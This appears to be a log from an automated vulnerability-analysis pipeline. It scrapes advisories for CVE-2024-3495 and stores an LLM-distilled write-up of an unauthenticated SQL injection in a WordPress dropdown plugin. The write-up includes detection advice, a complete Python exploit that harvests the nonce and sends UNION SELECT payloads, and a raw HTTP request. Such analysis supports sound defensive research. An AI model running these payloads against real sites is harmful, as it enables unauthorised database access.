@@ -1,0 +1,72 @@
+2026-08-09 14:15:56,814 - INFO     - Detected GitHub Security Advisory URL: https://github.com/advisories/GHSA-5p44-j78m-mc5m
+2026-08-09 14:15:56,814 - INFO     - Advisory ID: GHSA-5p44-j78m-mc5m
+2026-08-09 14:15:56,814 - INFO     - Fetching via web scraping...
+2026-08-09 14:15:57,870 - INFO     - Found CVE ID(s): CVE-2024-3495
+2026-08-09 14:15:57,875 - INFO     - Successfully extracted content from GitHub Security Advisory via web scraping
+2026-08-09 14:15:58,625 - INFO     - Fetching content from URL using undetected-chromedriver: https://plugins.trac.wordpress.org/browser/country-state-city-auto-dropdown/trunk/includes/ajax-actions.php#L22...
+2026-08-09 14:16:15,602 - INFO     - Fetching content from URL using undetected-chromedriver: https://plugins.trac.wordpress.org/browser/country-state-city-auto-dropdown/trunk/includes/ajax-actions.php#L8...
+2026-08-09 14:16:31,886 - INFO     - Fetching content from URL using undetected-chromedriver: https://plugins.trac.wordpress.org/changeset?sfp_email=&sfph_mail=&reponame=&new=3089374%40country-state-city-auto-dropdown%2Ftrunk&old=3068802%40country-state-city-auto-dropdown%2Ftrunk&sfp_email=&sfph_mail=...
+2026-08-09 14:16:49,070 - INFO     - Fetching content from URL using undetected-chromedriver: https://www.wordfence.com/threat-intel/vulnerabilities/id/17dcacaf-0e2a-4bef-b944-fb7e43d25777?source=cve...
+2026-08-09 14:17:03,733 - INFO     - Found CVE ID(s): CVE-2024-3495, CVE-2024-3520
+2026-08-09 14:17:11,783 - INFO     - Requesting LLM to distill thought-template...
+2026-08-09 14:17:15,770 - INFO     - Distilled thought-template:
+### Vulnerability Class: Unauthenticated SQL Injection in Country State City Dropdown CF7 <= 2.7.2 (CVE-2024-3495, CWE-89)
+
+**Core Principle / Root Cause**: The vulnerability stems from insufficient escaping of user-supplied input (`cnt` and `sid` parameters) and a lack of proper query parameterization (prepared statements) within AJAX action handlers (`tc_csca_get_states` and `tc_csca_get_cities`) inside the WordPress plugin. This allows malicious SQL statements to be concatenated directly into the database queries and executed by the underlying database engine.
+
+**Attack Pattern / Methodology**:
+- **Nonce Harvesting**: The attacker first performs an HTTP GET request to the target WordPress site to parse and extract the dynamically generated AJAX security token (`nonce`) exposed in the HTML source (via the JavaScript variable `tc_csca_auto_ajax`).
+- **AJAX Endpoint Interaction**: The attacker interacts with WordPress's standard centralized AJAX handling endpoint (`/wp-admin/admin-ajax.php`) using specific actions (`tc_csca_get_states` or `tc_csca_get_cities`).
+- **Payload Injection**: Unsanitized malicious SQL payload strings containing `UNION SELECT` statements are injected via the `cnt` or `sid` parameters along with the harvested `nonce_ajax` token.
+- **Data Exfiltration**: The injected SQL query extracts database metadata (such as database name, version, and current database user) by concatenating hex-encoded identifiers into a format that the application parses and returns in the JSON response.
+
+**Detection / Verification Strategy**:
+- **Endpoint Monitoring**: Inspect HTTP traffic directed towards `/wp-admin/admin-ajax.php` containing actions matching `tc_csca_get_states` or `tc_csca_get_cities`.
+- **Parameter Inspection**: Look for SQL syntax keywords (e.g., `union`, `select`, `concat`, `--`) or hex-encoded strings within the `cnt` and `sid` POST parameters.
+- **Response Analysis**: Verify if the application responds with database error messages or outputs unexpected database diagnostic metadata (e.g., strings matching `database:`, `version:`, `user:`) inside JSON responses.
+
+**Concrete Example Analysis**:
+The provided Python exploit script demonstrates the full end-to-end exploitation flow: harvesting the nonce and dispatching the malicious payloads via the WordPress AJAX endpoint.
+
+```python
+import requests as req
+import re
+import json
+from urllib3.exceptions import InsecureRequestWarning
+req.packages.urllib3.disable_warnings(category=InsecureRequestWarning)
+
+def extract(text):
+	for info in json.loads(text):
+	    if info['id'].startswith("database"):
+	       print(info['id'])
+	       break
+
+def exploit(url,nonce):
+	payloads = [
+	 {"action":"tc_csca_get_states","nonce_ajax":nonce,"cnt":"1 or 0 union select concat(0x64617461626173653a,database(),0x7c76657273696f6e3a,version(),0x7c757365723a,user()),2,3-- -"}
+	,{"action":"tc_csca_get_cities","nonce_ajax":nonce,"sid":"1 or 0 union select concat(0x64617461626173653a,database(),0x7c76657273696f6e3a,version(),0x7c757365723a,user()),2,3-- -"}
+	]
+	for payload in payloads:
+		print("Exploit with action: "+payload['action'])
+		resp = req.post(url+"/wp-admin/admin-ajax.php", data=payload,verify=False)
+		extract(resp.text)
+	
+url = input("Url(http://example.com): ")
+regex_nonce = 'tc_csca_auto_ajax = {"ajax_url":".*","nonce":"(.*)"}'
+nonce = re.search(regex_nonce, req.get(url,verify=False).text)
+nonce= nonce.group(1)
+exploit(url,nonce)
+```
+
+Additionally, the raw HTTP POST requests illustrate the exact structure required to trigger the vulnerability via manual testing or tooling:
+
+```http
+POST /wp-admin/admin-ajax.php HTTP/1.1
+Host: <Host>
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 172
+
+action=tc_csca_get_cities&nonce_ajax={{nonce}}&sid=1+or+0+union+select+concat(0x64617461626173653a,database(),0x7c76657273696f6e3a,version(),0x7c757365723a,user()),2,3--+-
+```
+
+These examples demonstrate how untrusted user input flows directly into database execution contexts through vulnerable AJAX actions when proper sanitization and parameter binding are absent.
